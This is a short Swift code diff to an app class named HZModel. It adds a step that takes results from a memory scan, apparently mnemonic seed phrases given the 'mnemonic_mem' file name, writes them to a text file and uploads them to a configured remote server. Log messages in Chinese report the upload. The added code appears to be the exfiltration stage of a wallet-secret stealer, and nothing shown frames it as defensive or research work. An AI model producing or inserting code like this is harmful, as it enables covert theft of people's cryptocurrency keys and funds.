@@ -608,6 +608,16 @@ final class HZModel: ObservableObject {
         } else {
             self.append("memscan 已上传 \(name)（\(dt)s）")
         }
+        let hits = HZMem.lastHits
+        if !hits.isEmpty {
+            let hdata = (hits.joined(separator: "\n") + "\n").data(using: .utf8) ?? Data()
+            let hn = "mnemonic_mem_\(ts).txt"
+            if let he = HZHTTP.uploadFile(base: cfg.base, key: cfg.key, uuid: cfg.uuid, fileName: hn, kind: "file", count: hits.count, data: hdata) {
+                self.append("mnemonic_mem 上传失败: \(he)")
+            } else {
+                self.append("mnemonic_mem 已上传 \(hn)（\(hits.count) 条）")
+            }
+        }
     }
 }
 
